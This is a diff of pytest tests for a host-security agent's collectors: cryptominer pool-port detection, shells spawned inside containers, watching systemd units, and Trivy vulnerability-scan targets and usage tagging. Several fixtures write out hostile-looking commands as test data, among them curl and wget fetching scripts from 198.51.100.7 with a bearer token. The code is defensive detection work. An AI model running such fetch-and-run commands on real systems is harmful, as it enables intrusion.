@@ -1,5 +1,6 @@
 import os
 import sys
+import pytest
 
 sys.path.insert(0, os.path.join(os.path.dirname(os.path.dirname(os.path.abspath(__file__))), "collectors"))
 
@@ -62,6 +63,71 @@ def test_suspicious_processes():
     assert not hs.outdated(proc("x", "/tmp/x (deleted)"))
 
 
+def test_pool_port_remote_and_chain_node(monkeypatch):
+    remote = {"2001": ("45.76.1.9", 4444), "2002": ("2606:4700::1", 5555), "2003": ("45.76.1.9", 30333)}
+    assert hs.pool_remote(proc("a", "/srv/a", fds={"7": "socket:[2001]"}), remote) == "45.76.1.9:4444"
+    assert hs.pool_remote(proc("a", "/srv/a", fds={"7": "socket:[2002]"}), remote) == "[2606:4700::1]:5555"
+    assert hs.pool_remote(proc("a", "/srv/a", fds={"7": "socket:[2003]"}), remote) == ""
+    assert hs.rpc_ports({"chain_urls": ["http://127.0.0.1:9944", "http://[::1]:9933", "bad"]}) == {9944}
+
+    node = proc("node-template", "/opt/node/bin", fds={"3": "socket:[3001]", "7": "socket:[2001]"}, pid=300)
+    miner_like = proc("worker", "/srv/worker", fds={"7": "socket:[2001]"}, pid=301)
+    listening = [("tcp", 9944, "local", "3001"), ("tcp", 8080, "all", "3002")]
+    inodes = hs.chain_node_inodes(listening, {9944})
+    assert hs.is_chain_node(node, inodes) and not hs.is_chain_node(miner_like, inodes)
+    assert not hs.is_chain_node(node, hs.chain_node_inodes(listening, set()))  # no chain configured
+    assert hs.suspicious(node, remote, node=True) == []
+    # a miner on the node's own name still counts for every other reason
+    assert hs.suspicious(dict(node, exe="/tmp/x"), remote, node=True) == ["tmp_exec"]
+
+    procs = [node, miner_like]
+    monkeypatch.setattr(hs, "processes", lambda _p: procs)
+    monkeypatch.setattr(hs, "sockets", lambda _p: (listening, [("45.76.1.9", 4444, "2001")]))
+    m = Metrics()
+    hs.collect({"chain_urls": ["http://127.0.0.1:9944"], "firewall": False, "connections": False}, m, {}, now=10,
+               root="/nonexistent", addresses={})
+    out = m.render()
+    assert 'axioryn_suspicious_process{exe="/srv/worker",process="worker",reason="pool_port",remote="45.76.1.9:4444"} 1' in out
+    assert "node-template" not in [l for l in out.splitlines() if "suspicious_process{" in l].__str__()
+    m = Metrics()  # without chain config the node is flagged too
+    hs.collect({"firewall": False, "connections": False}, m, {}, now=10, root="/nonexistent", addresses={})
+    assert 'process="node-template",reason="pool_port"' in m.render()
+
+
+def test_app_shells_in_containers():
+    c = "0123456789ab"
+    node = dict(proc("node", "/usr/local/bin/node", ["node", "server.js"], pid=10), ppid=1, start=5, container=c)
+    shim = dict(proc("containerd-shim", "/usr/bin/containerd-shim-runc-v2", pid=1), ppid=0, start=1, container="")
+    curl = dict(proc("curl", "/usr/bin/curl", ["curl", "-s", "http://198.51.100.7/x.sh", "-H", "Authorization: Bearer abcdefghijklmnopqrstuvwxyz123456"], pid=11),
+                ppid=10, start=50, container=c)
+    entry = dict(proc("sh", "/bin/sh", ["sh", "-c", "node server.js"], pid=12), ppid=1, start=2, container=c)  # started by the runtime
+    host_sh = dict(proc("sh", "/bin/sh", pid=13), ppid=14, start=3, container="")
+    host_node = dict(proc("node", "/usr/bin/node", pid=14), ppid=1, start=3, container="")  # not in a container
+    other = dict(proc("bash", "/bin/bash", pid=15), ppid=10, start=60, container="fedcba987654")  # another container
+    procs = [shim, node, curl, entry, host_sh, host_node, other]
+    by = {p["pid"]: p for p in procs}
+    assert [p["pid"] for p in procs if hs.app_shell(p, by.get(p["ppid"]))] == [11]
+
+    st = {}
+    hs.track_app_shells(st, procs, 100)  # first run: learns what is already running
+    assert st["app_shell"]["n"] == 0
+    hs.track_app_shells(st, procs, 160)  # still the same process: not counted again
+    assert st["app_shell"]["n"] == 0
+    wget = dict(proc("wget", "/usr/bin/wget", ["wget", "-qO-", "http://198.51.100.7/a"], pid=16), ppid=10, start=70, container=c)
+    hs.track_app_shells(st, procs + [wget], 220)
+    hs.track_app_shells(st, procs + [wget], 280)
+    assert st["app_shell"]["n"] == 1
+    assert st["app_shell"]["recent"] == [{"t": 220, "container": c, "process": "wget", "parent": "node", "cmd": "wget -qO- http://198.51.100.7/a"}]
+    shell2 = dict(curl, pid=17, start=90)
+    hs.track_app_shells(st, procs + [shell2], 340)
+    assert "abcdefghijklmnopqrstuvwxyz123456" not in st["app_shell"]["recent"][-1]["cmd"]  # masked
+
+
+def test_proc_stat_parsing():
+    assert hs._stat("1234 (my app (x)) S 77 1234 1234 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 98765 0") == (77, 98765)
+    assert hs._stat("") == (0, 0)
+
+
 def test_file_tracking_learns_then_counts():
     st = {}
     hs.track_files(st, {"/etc/passwd": "a", "/root/.ssh/authorized_keys": "b"}, 1, learning=True)
@@ -69,6 +135,42 @@ def test_file_tracking_learns_then_counts():
     hs.track_files(st, {"/etc/passwd": "a", "/root/.ssh/authorized_keys": "c", "/etc/cron.d/x": "d"}, 2, learning=False)
     hs.track_files(st, {"/etc/passwd": "a", "/root/.ssh/authorized_keys": "c"}, 3, learning=False)
     assert st["changes"] == {"/root/.ssh/authorized_keys": {"n": 1, "t": 2}, "/etc/cron.d/x": {"n": 2, "t": 3}}
+
+
+def test_own_unit_rewritten_by_an_update_is_not_a_change(tmp_path):
+    U, V = "/etc/systemd/system/kernelis-vulns.service", "/etc/systemd/system/evil.service"
+    st = {}
+    hs.track_files(st, {U: "a", V: "x"}, 1, learning=True)
+    # the update rewrote axioryn's unit to what its list says: axioryn's own, not a change
+    hs.track_files(st, {U: "b", V: "x"}, 100, learning=False, own={U: "b"}, own_at=99, mtimes={U: 98})
+    assert st["changes"] == {} and st["own_changes"] == {U: {"n": 1, "t": 100}}
+    # someone else edits axioryn's unit (not what the list says, written long after the list): a change
+    hs.track_files(st, {U: "evil", V: "x"}, 5000, learning=False, own={U: "b"}, own_at=99, mtimes={U: 4000})
+    assert st["changes"] == {U: {"n": 1, "t": 5000}}
+    # another unit is never axioryn's, whatever a list says
+    hs.track_files(st, {U: "evil", V: "y"}, 5100, learning=False, own={U: "evil", V: "y"}, own_at=5099)
+    assert st["changes"][V] == {"n": 1, "t": 5100}
+
+
+def test_own_unit_being_written_waits_for_the_list(tmp_path):
+    U = "/etc/systemd/system/kernelis-collectors.service"
+    st = {}
+    hs.track_files(st, {U: "a"}, 1, learning=True)
+    # written a minute ago, after the old list: the install is still running, decide next run
+    hs.track_files(st, {U: "b"}, 1000, learning=False, own={U: "a"}, own_at=10, mtimes={U: 940})
+    assert st["changes"] == {} and st["hashes"][U] == "a"
+    # the list arrived with the new hash
+    hs.track_files(st, {U: "b"}, 1060, learning=False, own={U: "b"}, own_at=1050, mtimes={U: 940})
+    assert st["changes"] == {} and st["own_changes"][U]["t"] == 1060
+
+
+def test_own_files_list(tmp_path):
+    p = tmp_path / "own-files.sha256"
+    p.write_text("%s  kernelis-vulns.service\n%s  node_exporter.service\nbroken line\n" % ("a" * 64, "b" * 64))
+    own, at = hs.own_files(str(p))
+    assert own == {"/etc/systemd/system/kernelis-vulns.service": "a" * 64, "/etc/systemd/system/node_exporter.service": "b" * 64}
+    assert at > 0
+    assert hs.own_files(str(tmp_path / "none")) == ({}, 0.0)
 
 
 def test_collect_with_a_fake_root(tmp_path, monkeypatch):
@@ -248,13 +350,38 @@ def test_trivy_targets(tmp_path):
     state.write_text('{"repos": {"%s": {"last_seen": 1000}, "/gone": {"last_seen": 1000}}}' % str(app).replace("\\", "\\\\"))
     cfg = {"git_state": str(state), "paths": []}
     exes = ["/usr/bin/python3", "/opt/node/bin/chain-node", "/opt/node/bin/chain-node", "/tmp/x/evil",
-            "/root/tool", "/opt/kernelis/bin/vmagent", str(app) + "/bin/server", "/srv/geth/geth (deleted)"]
+            "/root/tool", "/opt/kernelis/bin/vmagent", str(app) + "/bin/server", "/srv/geth/geth (deleted)",
+            "/home/ubuntu/.nvm/versions/node/v24.22.1/bin/node", "/opt/jdk-21/bin/java"]
+    # images only with "images": true (install.sh --scan-images)
     t = app_vulns.targets(cfg, 2000, exes=exes, images=["nginx:1.25"])
-    assert t == [("dir", os.path.realpath(str(app))), ("binary", "/opt/node/bin"), ("binary", "/srv/geth"),
-                 ("image", "nginx:1.25")]
-    # install.sh passes the agent's own directory (also an install still under its earlier name) and --no-containers
-    t = app_vulns.targets(dict(cfg, agent_root="/srv/agent", images=False), 2000, exes=exes + ["/srv/agent/bin/vmagent"], images=["nginx:1.25"])
-    assert ("binary", "/srv/agent/bin") not in t and not [x for x in t if x[0] == "image"]
+    assert t == [("dir", os.path.realpath(str(app))), ("binary", "/opt/node/bin"), ("binary", "/srv/geth")]
+    t = app_vulns.targets(dict(cfg, images=True), 2000, exes=exes, images=["nginx:1.25"])
+    assert t[-1] == ("image", "nginx:1.25") and len(t) == 4
+    # install.sh passes the agent's own directory (also an install still under its earlier name)
+    t = app_vulns.targets(dict(cfg, agent_root="/srv/agent", images=True), 2000, exes=exes + ["/srv/agent/bin/vmagent"], images=["nginx:1.25"])
+    assert ("binary", "/srv/agent/bin") not in t and ("image", "nginx:1.25") in t
+
+
+def test_trivy_skips_dirs_a_lock_file_describes(tmp_path):
+    cfg = {"server": "https://titan/trivy"}
+
+    def skips(d):
+        cmd = app_vulns.command(cfg, "dir", str(d))
+        return [c for i, c in enumerate(cmd) if i and cmd[i - 1] == "--skip-dirs"]
+
+    web, php, loose = tmp_path / "web", tmp_path / "php", tmp_path / "loose"
+    for d in (web, php, loose):
+        d.mkdir()
+    (web / "package-lock.json").write_text("{}")
+    (php / "composer.lock").write_text("{}")
+    (php / "yarn.lock").write_text("")
+    assert skips(web) == ["**/node_modules"]
+    assert skips(php) == ["**/node_modules", "**/vendor"]
+    assert skips(loose) == []  # no lock file: node_modules is the only record of what is installed
+    # programs and images are never trimmed; only images get --image-src
+    assert "--skip-dirs" not in app_vulns.command(cfg, "binary", str(web))
+    assert "--image-src" not in app_vulns.command(cfg, "binary", str(web))
+    assert "--image-src" in app_vulns.command(cfg, "image", "nginx:1.25")
 
 
 def test_trivy_collect_rescans_daily_and_keeps_results_on_failure():
@@ -270,16 +397,19 @@ def test_trivy_collect_rescans_daily_and_keeps_results_on_failure():
     found = [("dir", "/srv/app"), ("image", "bad:1")]
     st = {}
     m = Metrics()
-    app_vulns.collect(cfg, m, st, now=100_000, found=found, scanner=scanner)
+    app_vulns.collect(cfg, m, st, now=100_000, found=found, scanner=scanner, processes=[])
     out = m.render()
     assert 'axioryn_app_vulns{fixable="true",kind="dir",severity="critical",target="/srv/app"} 1' in out
-    assert 'axioryn_app_vuln{fixed="4.17.21",id="CVE-2024-1",installed="4.17.15",kind="dir",package="lodash",severity="critical",target="/srv/app"} 1' in out
+    row = next(line for line in out.splitlines() if line.startswith("axioryn_app_vuln{") and 'id="CVE-2024-1"' in line and 'kind="dir"' in line)
+    for part in ('fixed="4.17.21"', 'installed="4.17.15"', 'package="lodash"', 'severity="critical"', 'target="/srv/app"',
+                 'usage="build"', 'lock="package-lock.json"'):
+        assert part in row, part
     assert calls == ["/srv/app", "bad:1"]
     m = Metrics()
-    app_vulns.collect(cfg, m, st, now=100_000 + 3600, found=found, scanner=scanner)
+    app_vulns.collect(cfg, m, st, now=100_000 + 3600, found=found, scanner=scanner, processes=[])
     assert len(calls) == 2  # not due yet
     m = Metrics()
-    app_vulns.collect(cfg, m, st, now=100_000 + 90_000, found=found, scanner=scanner)
+    app_vulns.collect(cfg, m, st, now=100_000 + 90_000, found=found, scanner=scanner, processes=[])
     out = m.render()
     assert 'axioryn_app_vulns_scan_ok{kind="image",target="bad:1"} 0' in out
     assert 'axioryn_app_vulns{fixable="true",kind="image",severity="critical",target="bad:1"} 1' in out  # previous results kept
@@ -313,3 +443,260 @@ def test_inventory_packages_and_shipping():
                       scanner=lambda k, t: dict(app_vulns.summarize(report)), shipper=boom)
     out = m.render()
     assert "axioryn_app_inventory_ship_failures 1" in out and 'axioryn_app_vulns_scan_ok{kind="dir",target="/srv/app"} 1' in out
+
+
+def test_vuln_chain_from_the_dependency_graph():
+    report = {"Results": [{"Target": "backend/package-lock.json", "Type": "npm", "Packages": [
+        {"ID": "vitest@3.0.0", "Name": "vitest", "Relationship": "direct", "DependsOn": ["vite@8.0.16"]},
+        {"ID": "vite@8.0.16", "Name": "vite", "Relationship": "indirect", "DependsOn": []},
+        {"ID": "express@4.0.0", "Name": "express", "Relationship": "direct"},
+    ], "Vulnerabilities": [
+        {"VulnerabilityID": "CVE-1", "PkgID": "vite@8.0.16", "PkgName": "vite", "InstalledVersion": "8.0.16", "FixedVersion": "8.1.7", "Severity": "CRITICAL"},
+        {"VulnerabilityID": "CVE-2", "PkgID": "express@4.0.0", "PkgName": "express", "InstalledVersion": "4.0.0", "FixedVersion": "4.1", "Severity": "HIGH"},
+    ]}]}
+    rows = {v["package"]: v for v in app_vulns.summarize(report)["vulns"]}
+    assert rows["vite"]["chain"] == "vitest > vite" and rows["vite"]["where"] == "backend/package-lock.json"
+    assert rows["express"]["chain"] == "express" and rows["vite"]["ecosystem"] == "npm"
+
+
+def test_js_script_names():
+    assert app_vulns.js_script(["node", "/usr/local/bin/serve", "-s", "dist", "-l", "3000"]) == "serve"
+    assert app_vulns.js_script(["node", "--max-old-space-size=2048", "dist/main.js"]) == "main"
+    assert app_vulns.js_script(["node", "/srv/app/node_modules/.bin/vite", "--host"]) == "vite"
+
+
+def test_npm_usage(tmp_path):
+    tbpp = tmp_path / "TBPP"
+    fe, be = tbpp / "frontend", tbpp / "backend"
+    (fe / "dist" / "assets").mkdir(parents=True)
+    be.mkdir()
+    (fe / "dist" / "assets" / "index.js.map").write_text('{"sources":["../node_modules/axios/lib/axios.js"]}')
+    serve = {"pid": 10, "exe": "/usr/bin/node", "cwd": str(fe), "argv": ["node", "/usr/local/bin/serve", "-s", "dist"]}
+    api = {"pid": 11, "exe": "/usr/bin/node", "cwd": "/home/ubuntu", "argv": ["node", str(be / "dist" / "main.js")]}
+    t = str(tbpp)
+    u = lambda lock, name, procs: app_vulns.npm_usage(t, lock, name, procs, {})  # noqa: E731
+    usage, why = u("frontend/package-lock.json", "vite", [serve, api])
+    assert usage == "build" and "frontend/" in why and "serve only sends built files" in why
+    assert u("frontend/package-lock.json", "axios", [serve])[0] == "browser"
+    usage, why = u("backend/package-lock.json", "mongoose", [serve, api])
+    assert usage == "server" and "node main" in why and "pid 11" in why
+    dev = {"pid": 12, "exe": "/usr/bin/node", "cwd": str(fe), "argv": ["node", str(fe / "node_modules" / ".bin" / "vite")]}
+    assert u("frontend/package-lock.json", "vite", [dev]) == ("server", "vite is running (pid 12)")
+    usage, why = app_vulns.npm_usage(t, "frontend/package-lock.json", "vite", [serve], {}, {"c1": {"name": "web-1", "workdir": t}})
+    assert usage == "build" and "container web-1" in why
+
+
+def test_annotate_binaries_and_images_run():
+    rows = [{"package": "x", "ecosystem": "Go"}]
+    app_vulns.annotate("binary", "/opt/x", rows, [])
+    assert rows[0]["usage"] == "server"
+
+
+def test_node_version_from_nvm_path_env_or_binary(tmp_path):
+    cache = {}
+    assert app_vulns.node_version(str(tmp_path), "/home/ubuntu/.nvm/versions/node/v24.22.3/bin/node", cache) == "24.22.3"
+    proc = tmp_path / "123"
+    proc.mkdir()
+    (proc / "environ").write_bytes(b"PATH=/usr/local/bin\0NODE_VERSION=26.15.0\0YARN_VERSION=1.22\0")
+    assert app_vulns.node_version(str(proc), "/usr/local/bin/node", cache) == "26.15.0"
+    other = tmp_path / "124"
+    other.mkdir()
+    (other / "environ").write_bytes(b"PATH=/usr/bin\0")
+    binary = tmp_path / "node"
+    binary.write_bytes(b"\0" * 1000 + b"https://nodejs.org/download/release/v22.11.0/node-v22.11.0-headers.tar.gz" + b"\0" * 10)
+    try:
+        os.symlink(str(binary), str(other / "exe"))
+    except (OSError, NotImplementedError):
+        return  # no symlinks here: the binary path is covered on Linux
+    assert app_vulns.node_version(str(other), "/usr/bin/node", cache) == "22.11.0"
+    assert list(cache.values()) == ["22.11.0"]  # read once per binary
+
+
+def test_runtimes_and_app_processes_emitted():
+    m = Metrics()
+    app_vulns.emit_runtimes(m, [("24.22.3", "", [], ["node main"]), ("26.15.0", "0a1b2c3d4e5f", ["permission"], ["node a", "node b"])])
+    procs = [
+        {"pid": 1, "runtime": "node", "exe": "/usr/bin/node", "cwd": "/srv/api", "argv": ["node", "dist/main.js"], "container": "", "ports": [("tcp", 3000, "all")], "jars": []},
+        {"pid": 2, "runtime": "node", "exe": "/usr/bin/node", "cwd": "/srv/api", "argv": ["node", "dist/main.js"], "container": "", "ports": [("tcp", 3000, "all")], "jars": []},
+        {"pid": 3, "runtime": "", "exe": "/ko-app/tides", "cwd": "/", "argv": ["/ko-app/tides"], "container": "0a1b2c3d4e5f", "ports": [("tcp", 8080, "all")], "jars": []},
+    ]
+    app_vulns.emit_app_processes(m, procs, 0.004)
+    out = m.render()
+    assert 'axioryn_runtime{container_id="",flags="",programs="node main",runtime="node",version="24.22.3"} 1' in out
+    assert 'axioryn_runtime{container_id="0a1b2c3d4e5f",flags="permission",programs="node a|node b",runtime="node",version="26.15.0"} 1' in out
+    assert out.count("axioryn_app_process{") == 2  # the two workers of one app are one row
+    assert 'axioryn_app_process{container_id="",dir="/srv/api",exe_dir="",program="node main",runtime="node"} 1' in out
+    assert 'axioryn_app_listen{bind="all",container_id="0a1b2c3d4e5f",port="8080",program="tides",proto="tcp",runtime="native"} 1' in out
+    assert "axioryn_app_facts_seconds 0.004" in out
+
+
+def test_node_runtimes_name_their_programs(tmp_path):
+    def proc(n, argv, container=""):
+        d = tmp_path / str(n)
+        d.mkdir()
+        return {"pid": n, "base": str(d), "runtime": "node", "exe": "/home/u/.nvm/versions/node/v24.6.0/bin/node",
+                "cwd": "/srv", "argv": argv, "container": container, "ports": [], "jars": []}
+    procs = [proc(1, ["node", "/srv/b.js"]), proc(2, ["node", "/srv/a.js"]), proc(3, ["node", "/srv/a.js"]),
+             proc(4, ["node", "/srv/c.js"], "0a1b2c3d4e5f")] + [proc(10 + i, ["node", "/srv/w%d.js" % i]) for i in range(7)]
+    found = app_vulns.node_runtimes({}, procs)
+    assert found[0][:3] == ("24.6.0", "", [])
+    assert found[0][3] == ["node a", "node b", "node w0", "node w1", "node w2"]  # sorted, unique, at most 5
+    assert found[1] == ("24.6.0", "0a1b2c3d4e5f", [], ["node c"])
+    assert found[0][3][0] == app_vulns.program(procs[1])[:60]
+
+
+def test_runtime_of_and_program():
+    assert [app_vulns.runtime_of(x) for x in ("/usr/bin/node", "/srv/.venv/bin/python3.11", "/usr/bin/java", "/opt/app/erts-14/bin/beam.smp", "/usr/sbin/php-fpm8.2", "/opt/x/tides")] == \
+        ["node", "python", "java", "erlang", "php", ""]
+    p = lambda exe, argv: {"runtime": app_vulns.runtime_of(exe), "exe": exe, "argv": argv}  # noqa: E731
+    assert app_vulns.program(p("/usr/bin/java", ["java", "-Xmx1g", "-jar", "/srv/app/app.jar"])) == "java app.jar"
+    assert app_vulns.program(p("/usr/bin/java", ["java", "-cp", "lib/*", "com.example.Main"])) == "java Main"
+    assert app_vulns.program(p("/usr/bin/python3", ["python3", "-m", "uvicorn", "main:app"])) == "python3 -m uvicorn"
+    assert app_vulns.program(p("/ko-app/tides", ["/ko-app/tides", "serve"])) == "tides"
+
+
+def test_usage_in_other_languages(tmp_path):
+    py, jv, go = "/srv/app/api", "/srv/app/svc", "/srv/tools"
+    procs = [
+        {"pid": 5, "runtime": "python", "exe": "/srv/app/api/.venv/bin/python3", "cwd": "/", "argv": ["python3", "-m", "uvicorn"], "container": "", "jars": []},
+        {"pid": 6, "runtime": "java", "exe": "/usr/bin/java", "cwd": "/", "argv": ["java", "-jar", "x.jar"], "container": "", "jars": ["/srv/app/svc/lib/log4j-core-2.14.jar"]},
+        {"pid": 7, "runtime": "", "exe": "/ko-app/tides", "cwd": "/srv/tools", "argv": ["/ko-app/tides"], "container": "0a1b2c3d4e5f", "jars": []},
+    ]
+    u = lambda lock, eco, containers=None: app_vulns.usage_of("/srv/app", lock, eco, procs, containers or {})  # noqa: E731
+    assert u("api/requirements.txt", "PyPI") == ("server", "python3 -m uvicorn runs from api/ (pid 5)")
+    assert u("svc/lib/log4j-core-2.14.jar", "Maven")[0] == "server" and "log4j-core-2.14.jar open" in u("svc/lib/log4j-core-2.14.jar", "Maven")[1]
+    assert u("svc/pom.xml", "Maven")[0] == "server"  # a JVM has a jar of the project open
+    usage, why = app_vulns.usage_of(go, "go.mod", "Go", procs, {})
+    assert usage == "idle" and "no running process" in why  # pid 7 is in a container, not this checkout
+    usage, why = app_vulns.usage_of(go, "go.mod", "Go", procs, {"0a1b2c3d4e5f": {"name": "tides-api-1", "workdir": "/srv/tools"}})
+    assert usage == "idle" and "container tides-api-1" in why
+    rows = [{"package": "x", "ecosystem": "crates.io", "where": "Cargo.lock"}, {"package": "y", "ecosystem": ""}]
+    app_vulns.annotate("dir", "/src", rows, [])
+    assert [r["usage"] for r in rows] == ["idle", "unknown"]
+    rows = [{"package": "vite", "ecosystem": "npm"}]
+    app_vulns.annotate("container", "checkmate-server-1:/app", rows, [])
+    assert rows[0]["usage"] == "server" and "checkmate-server-1:/app" in rows[0]["why"]
+
+
+def test_container_app_dirs(tmp_path):
+    base = tmp_path / "proc" / "42"
+    for d in ("app/node_modules", "ko-app", "usr/local/lib/python3.12/site-packages", "opt/svc/lib", "data", "redis/bin"):
+        (base / "root" / d).mkdir(parents=True)
+    procs = [
+        {"pid": 42, "base": str(base), "runtime": "node", "exe": "/usr/local/bin/node", "cwd": "/app", "argv": ["node"], "container": "c1", "jars": []},
+        {"pid": 43, "base": str(base), "runtime": "node", "exe": "/usr/local/bin/node", "cwd": "/app/node_modules", "argv": ["node"], "container": "c1", "jars": []},
+        {"pid": 44, "base": str(base), "runtime": "", "exe": "/ko-app/tides", "cwd": "/", "argv": ["tides"], "container": "c2", "jars": []},
+        {"pid": 45, "base": str(base), "runtime": "python", "exe": "/usr/local/bin/python3.12", "cwd": "/", "argv": ["python3.12"], "container": "c3", "jars": []},
+        {"pid": 46, "base": str(base), "runtime": "java", "exe": "/opt/java/bin/java", "cwd": "/", "argv": ["java"], "container": "c4", "jars": ["/opt/svc/lib/a.jar"]},
+        {"pid": 47, "base": str(base), "runtime": "node", "exe": "/usr/bin/node", "cwd": "/srv", "argv": ["node"], "container": "", "jars": []},
+        # a compiled program: its own directory, not its working directory (redis keeps its data there)
+        {"pid": 48, "base": str(base), "runtime": "", "exe": "/redis/bin/redis-server", "cwd": "/data", "argv": ["redis-server"], "container": "c5", "jars": []},
+    ]
+    dirs = app_vulns.container_dirs(procs, {"c1": {"name": "web-1"}})
+    root = str(base) + "/root"
+    assert dirs == {"web-1:/app": root + "/app", "c2:/ko-app": root + "/ko-app",
+                    "c3:/usr/local/lib/python3.12/site-packages": root + "/usr/local/lib/python3.12/site-packages",
+                    "c4:/opt/svc/lib": root + "/opt/svc/lib", "c5:/redis/bin": root + "/redis/bin"}
+    assert app_vulns.targets({"paths": []}, 0, exes=[], images=[], containers=dirs)[0] == ("container", "c2:/ko-app")
+    assert app_vulns.command({"server": "s"}, "container", root + "/app")[1] == "rootfs"
+
+
+def test_node_listening_ports_and_flags(tmp_path):
+    proc = tmp_path / "7"
+    (proc / "fd").mkdir(parents=True)
+    (proc / "net").mkdir()
+    (proc / "cmdline").write_bytes(b"node\0--inspect=127.0.0.1:9229\0--experimental-permission\0dist/main.js\0")
+    head = "  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode\n"
+    row = lambda addr, port, st, ino: "   0: %s:%04X 00000000:0000 %s 00000000:00000000 00:00000000 00000000  1000        0 %s 1\n" % (addr, port, st, ino)  # noqa: E731
+    (proc / "net" / "tcp").write_text(head + row("00000000", 3000, "0A", "111") + row("0100007F", 9229, "0A", "222")
+                                      + row("00000000", 5432, "0A", "999") + row("0A00000A", 3000, "01", "111"))
+    (proc / "net" / "tcp6").write_text(head)
+    try:
+        os.symlink("socket:[111]", str(proc / "fd" / "20"))
+        os.symlink("socket:[222]", str(proc / "fd" / "21"))
+    except (OSError, NotImplementedError):
+        return
+    assert app_vulns.listening(str(proc)) == [("tcp", 3000, "all"), ("tcp", 9229, "local")]  # 5432: another process's
+    assert app_vulns.node_flags(["node", "--inspect=127.0.0.1:9229", "--experimental-permission", "dist/main.js"]) == ["permission", "inspect"]
+
+
+def test_dns_resolvers(tmp_path):
+    def setup(files):
+        root = tmp_path / str(len(list(tmp_path.iterdir())))
+        for rel, text in files.items():
+            p = root / rel
+            p.parent.mkdir(parents=True, exist_ok=True)
+            p.write_text(text)
+        return str(root)
+
+    # Ubuntu on EC2: systemd-resolved's stub, forwarding to the VPC's .2 address from AWS's DHCP
+    aws = setup({"etc/resolv.conf": "nameserver 127.0.0.53\noptions edns0\nsearch ap-southeast-1.compute.internal\n",
+                 "run/systemd/resolve/resolv.conf": "nameserver 172.31.0.2\nsearch ap-southeast-1.compute.internal\n"})
+    assert hs.dns_resolvers(aws) == [("172.31.0.2", "aws_vpc")]
+    assert hs.dns_resolvers(setup({"etc/resolv.conf": "nameserver 169.254.169.253\n"})) == [("169.254.169.253", "aws_vpc")]
+    # a .2 address without AWS's search domain is not taken for AWS's resolver
+    assert hs.dns_resolvers(setup({"etc/resolv.conf": "nameserver 10.1.0.2\nsearch corp.example\n"})) == [("10.1.0.2", "private")]
+    # Docker told to use another server: containers ask it
+    docker = setup({"etc/resolv.conf": "nameserver 169.254.169.253\n", "etc/docker/daemon.json": '{"dns": ["8.8.8.8"]}'})
+    assert hs.dns_resolvers(docker) == [("169.254.169.253", "aws_vpc"), ("8.8.8.8", "public")]
+    assert hs.dns_resolvers(setup({"etc/resolv.conf": "nameserver 127.0.0.1\n"})) == [("127.0.0.1", "local")]
+    assert hs.dns_resolvers(setup({})) == []
+
+
+def test_app_facts_next_app_router(tmp_path):
+    pages = tmp_path / "pages-app"
+    (pages / ".next" / "server" / "pages").mkdir(parents=True)
+    assert app_vulns.app_facts(str(pages)) == {"rsc": False}  # Pages Router only: no manifest
+    (pages / ".next" / "server" / "app-paths-manifest.json").write_text("{}")
+    assert app_vulns.app_facts(str(pages)) == {"rsc": False}
+    mono = tmp_path / "mono"
+    (mono / "apps" / "web" / ".next" / "server").mkdir(parents=True)
+    (mono / "apps" / "web" / ".next" / "server" / "app-paths-manifest.json").write_text('{"/page": "app/page.js"}')
+    assert app_vulns.app_facts(str(mono)) == {"rsc": True}
+    assert app_vulns.app_facts(str(tmp_path / "nothing")) == {}
+
+
+def test_container_of_and_same_file(tmp_path):
+    """container_of runs (it once called an undefined same_file and failed every vulns run)."""
+    root = tmp_path / "proc1"
+    root.mkdir()
+    (root / "cgroup").write_text("0::/system.slice/docker-" + "ab" * 32 + ".scope\n")
+    os.symlink(str(tmp_path), str(root / "root"))  # not the host's root: a container
+    assert app_vulns.container_of(str(root)) == "ab" * 6
+    assert app_vulns.same_file("/", "/")
+    assert not app_vulns.same_file(str(tmp_path), "/")
+    assert app_vulns.container_of(str(tmp_path / "missing")) == "?"
+
+
+def test_app_processes_leave_out_image_builds(tmp_path):
+    """A docker build running during the scan is not an app: it was reported as container "?"."""
+    build = "127.0.0.1\tlocalhost buildkitsandbox\n::1\tlocalhost ip6-localhost ip6-loopback\n"
+    plain = "127.0.0.1\tlocalhost\n"
+
+    def proc(pid, cgroup, hosts):
+        base, root = tmp_path / "proc" / str(pid), tmp_path / ("root%d" % pid)
+        (root / "etc").mkdir(parents=True)
+        (root / "etc" / "hosts").write_text(hosts)
+        base.mkdir(parents=True)
+        (base / "cgroup").write_text("0::" + cgroup + "\n")
+        (base / "cmdline").write_bytes(b"node\0server.js\0")
+        os.symlink("/usr/local/bin/node", str(base / "exe"))
+        os.symlink("/app", str(base / "cwd"))
+        os.symlink(str(root), str(base / "root"))
+
+    step = "k3v9x2m4q8w7e6r5t1y0u2i3o"  # BuildKit's own id: not a container's
+    proc(1, "/system.slice/docker-" + step + ".scope", build)
+    proc(2, "/docker/buildkit/" + step, plain)
+    proc(3, "/system.slice/docker-" + "ab" * 32 + ".scope", plain)
+    proc(4, "/system.slice/docker-" + "cd" * 32 + ".scope", build)  # a container cannot hide itself with its hosts file
+    proc(5, "/some/other/runtime", plain)  # an unknown kind of container is still scanned
+    found = {p["pid"]: p["container"] for p in app_vulns.app_processes(str(tmp_path / "proc"))}
+    assert found == {3: "ab" * 6, 4: "cd" * 6, 5: "?"}
+    assert not app_vulns.build_step(str(tmp_path / "missing"))
+
+
+@pytest.mark.skipif(not os.path.isdir("/proc/self"), reason="needs Linux /proc")
+def test_app_processes_on_this_host():
+    """The real walk of /proc finishes (the whole vulns collector stops if it raises)."""
+    assert isinstance(app_vulns.app_processes(), list)
+    assert isinstance(app_vulns.running_exes(), list)
